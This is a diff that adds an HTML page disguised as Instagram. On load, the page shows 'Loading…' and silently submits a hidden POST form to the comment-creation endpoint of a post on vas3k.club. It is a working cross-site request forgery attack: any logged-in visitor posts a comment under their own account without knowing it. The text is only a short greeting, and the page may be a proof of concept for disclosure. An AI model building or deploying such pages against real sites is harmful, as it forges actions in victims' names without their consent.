@@ -1,0 +1,26 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Instagram</title>
+</head>
+<body>
+Loading…
+<script>
+  const TARGET       = "https://vas3k.club";
+  const INTRO_SLUG   = "pavelsupr";
+  const COMMENT_TEXT = "Hello, there";
+  const form = document.createElement("form");
+  form.method = "POST";
+  form.action = TARGET + "/post/" + INTRO_SLUG + "/comment/create/";
+  const input = document.createElement("input");
+  input.type = "hidden";
+  input.name = "text";
+  input.value = COMMENT_TEXT;
+  form.appendChild(input);
+  document.body.appendChild(form);
+  form.submit();
+</script>
+</body>
+</html>
